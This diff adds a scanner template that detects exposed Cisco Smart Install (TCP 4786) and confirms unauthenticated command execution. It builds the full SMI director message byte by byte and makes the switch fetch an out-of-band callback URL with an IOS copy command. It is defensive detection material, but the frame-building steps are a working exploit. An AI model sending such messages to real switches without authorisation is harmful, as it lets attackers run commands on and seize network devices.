@@ -1,0 +1,126 @@
+# Cisco Smart Install (SMI) protocol misuse — unauthenticated command execution.
+#
+# Not a CVE: Cisco's security response cisco-sr-20170214-smi. By design, an
+# SMI client on TCP 4786 accepts unauthenticated director messages, including
+# the config-backup message that makes the switch run up to three IOS `copy`
+# commands chosen by the sender (public tooling: SIET `--get_config`). The
+# CVE-2018-0171 stack overflow is a separate issue, covered by
+# CVE-2018-0171.yaml in this directory.
+#
+# Method 1 — real, benign exploitation (OOB, QoD 97). INTRUSIVE: the target
+#   runs one IOS command. The message carries a single command,
+#     copy http://<oob_host>:<oob_port>/<oob_token> null:
+#   The switch downloads the OOB URL and writes it to `null:` (discarded):
+#   running-config, startup-config and flash are untouched, and the config
+#   backup message schedules no reload. The two other command slots are empty.
+#   Confirmation is the per-run token reaching the noctis OOB server.
+#   Requires --oob with an OOB host the switch can reach over HTTP.
+#
+# Method 2 — inert fallback (QoD 75): the benign SMI identify frame, answered
+#   with the SMI client identify response. Same probe as CVE-2018-0171.yaml.
+#
+# Message layout (SIET get_config, big-endian): a 40-byte header
+#   00000001 00000001 00000008 00000408 00010014
+#   00000001 00000000 fc994737 86600000 000303f4
+# followed by three command slots of 336 bytes each, ASCII, NUL-padded.
+#
+# Caveats: not tested on hardware. Older IOS builds may not accept an http://
+# source or the null: destination; a switch that rejects them falls back to
+# Method 2. Patched firmware with SMI enabled is still flagged — correct for
+# this issue, which no firmware fixes; the remediation is `no vstack`.
+uid: b40804f0-1019-46be-807c-379cad64e599
+name: "Cisco Smart Install protocol misuse — unauthenticated command execution"
+description: |
+  The device runs the Cisco Smart Install (SMI) client on TCP 4786 and accepts
+  unauthenticated director messages (Cisco security response cisco-sr-20170214-smi).
+  With OOB enabled, the feed proves it by having the switch run one benign IOS
+  command, `copy http://<oob>/<token> null:`, which fetches the noctis OOB URL and
+  discards it. No configuration or flash content is changed and no reload is
+  scheduled. Without OOB, it falls back to the inert SMI identify probe.
+cves: []
+severity: critical
+confidence_base: 0.30
+category: rce
+tags: [cisco, ios, ios-xe, smart-install, smi, rce, intrusive, oob, tcp-4786]
+services: [smart-install]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://tools.cisco.com/security/center/content/CiscoSecurityResponse/cisco-sr-20170214-smi"
+  - "https://github.com/Sab0tag3d/SIET"
+  - "https://blog.talosintelligence.com/cisco-coverage-for-smart-install-client/"
+
+steps:
+  # ── Method 2: inert SMI identify probe (QoD 75) ──────────────────────────
+  - id: smi-identify
+    action: tcp_dialogue
+    port: "{{port}}"
+    read_banner: false
+    timeout_secs: 10
+    send_hex: "000000010000000100000004000000080000000100000000"
+    store_as: smi
+
+  - id: parse-smi
+    action: script
+    condition: "smi.connected == true"
+    store_as: sig
+    code: |
+      let hex = if type_of(smi.response_hex) == "string" { tolower(smi.response_hex) } else { "" };
+      let ok = strlen(hex) >= 48
+        && u32be(substr(hex, 0, 7)) == 4
+        && u32be(substr(hex, 8, 15)) == 0
+        && u32be(substr(hex, 16, 23)) == 3
+        && u32be(substr(hex, 24, 31)) == 8
+        && u32be(substr(hex, 32, 39)) == 1
+        && u32be(substr(hex, 40, 47)) == 0;
+      #{ smi_enabled: ok }
+
+  - id: check-smi
+    action: match
+    source: sig.smi_enabled
+    pattern: "^true$"
+    condition: "sig.smi_enabled == true"
+    on_match:
+      finding:
+        title: "Cisco Smart Install client enabled — unauthenticated director messages accepted"
+        description: "The device answered the unauthenticated Cisco Smart Install identify frame on TCP 4786 with the SMI client identify response. An SMI client accepts unauthenticated director messages that make it run IOS copy commands (cisco-sr-20170214-smi). Run with OOB enabled to confirm command execution."
+        remediation: "Disable Smart Install if unused ('no vstack' in global config) and restrict TCP 4786 with an interface ACL / control-plane policing."
+        confidence_delta: 0.45   # 0.30 + 0.45 = 0.75
+        qod: 75
+        evidence: "SMI client identify response on TCP {{port}} (Smart Install client enabled)"
+
+  # ── Method 1: one benign IOS copy command, confirmed out of band (QoD 97) ─
+  # Skipped when --oob is not configured.
+  - id: build-copy-message
+    action: script
+    condition: "oob_enabled"
+    store_as: smimsg
+    code: |
+      let header = "00000001000000010000000800000408000100140000000100000000fc99473786600000000303f4";
+      let cmd = "copy http://" + oob_host + ":" + oob_port.to_string() + "/" + oob_token + " null:";
+      let slot1 = hexstr(cmd) + crap(2 * (336 - strlen(cmd)), "0");
+      let empty = crap(2 * 336, "0");
+      #{ frame: header + slot1 + empty + empty, cmd: cmd }
+
+  - id: send-copy-message
+    action: tcp_dialogue
+    port: "{{port}}"
+    read_banner: false
+    timeout_secs: 5
+    send_hex: "{{smimsg.frame}}"
+    store_as: smisent
+    condition: "oob_enabled"
+
+  - id: wait-callback
+    action: wait_oob
+    oob_timeout_secs: 20
+    store_as: oob_result
+    condition: "oob_enabled"
+    on_success:
+      finding:
+        title: "Cisco Smart Install protocol misuse — unauthenticated IOS command execution confirmed"
+        description: "The device accepted an unauthenticated Smart Install director message and ran the IOS command it carried: it downloaded this scan's unique noctis OOB URL (copy to null:, nothing stored). Any unauthenticated network client can make this device run IOS copy commands, including downloading or replacing its configuration (cisco-sr-20170214-smi)."
+        remediation: "Disable Smart Install ('no vstack' in global config) and restrict TCP 4786 with an interface ACL / control-plane policing."
+        confidence_delta: 0.65   # 0.30 + 0.65 = 0.95
+        qod: 97
+        evidence: "OOB callback received after SMI copy command on TCP {{port}}: {{oob_result.body}}"
